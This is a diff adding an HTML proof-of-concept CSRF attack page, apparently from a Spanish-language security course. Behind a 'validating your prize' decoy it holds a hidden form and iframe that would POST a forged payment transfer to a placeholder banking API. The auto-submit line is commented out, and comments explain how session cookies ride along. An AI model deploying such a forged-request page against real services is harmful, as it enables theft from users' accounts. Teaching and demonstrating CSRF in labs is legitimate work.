@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<!--
+  PoC EDUCATIVA / DEFANGADA - Modulo 6 Objetivo 3 (CSRF)
+  Representa el "sitio atacante" del enunciado. NO se envia sola:
+  el submit automatico esta COMENTADO a proposito. Para demostrarlo en
+  laboratorio hay que descomentar esa linea. Usar solo contra *.bitsion.example
+  en un entorno controlado y con autorizacion.
+-->
+<html lang="es">
+<head>
+  <meta charset="utf-8">
+  <title>Felicitaciones: validando tu premio</title>
+  <style>
+    body { font-family: system-ui, sans-serif; text-align: center; padding: 4rem; }
+    .oculto { position: absolute; width: 0; height: 0; border: 0; visibility: hidden; }
+  </style>
+</head>
+<body>
+  <!-- 1. SENUELO: lo unico que la victima percibe en pantalla -->
+  <h1>Estamos validando tu premio...</h1>
+  <p>No cierres esta ventana.</p>
+
+  <!-- 2. DESTINO INVISIBLE: aqui "cae" la navegacion del form,
+          asi la pestana de la victima no cambia de URL -->
+  <iframe name="sumidero" class="oculto"></iframe>
+
+  <!-- 3. PETICION FALSIFICADA: mismo endpoint, metodo y Content-Type que
+          PaymentForm.jsx. x-www-form-urlencoded es el enctype por defecto
+          de un <form>, por eso es una "peticion simple" (sin preflight). -->
+  <form id="f" class="oculto" target="sumidero" method="POST"
+        action="https://api.bitsion.example/api/payments">
+    <input type="hidden" name="to"     value="CBU_DEL_ATACANTE_EJEMPLO">
+    <input type="hidden" name="amount" value="250000">
+  </form>
+
+  <script>
+    // 4. En un ataque real esto se ejecutaria solo:
+    //    document.getElementById('f').submit();
+    //
+    // Lo dejamos DESACTIVADO. El punto didactico: el navegador adjuntaria
+    // la cookie .Bitsion.Session porque pertenece a api.bitsion.example,
+    // sin que la victima haga clic. CORS en modo no-cors impediria LEER la
+    // respuesta, pero la peticion se ENVIA y se EJECUTA igual.
+    console.log('PoC CSRF cargada (envio desactivado).');
+  </script>
+</body>
+</html>
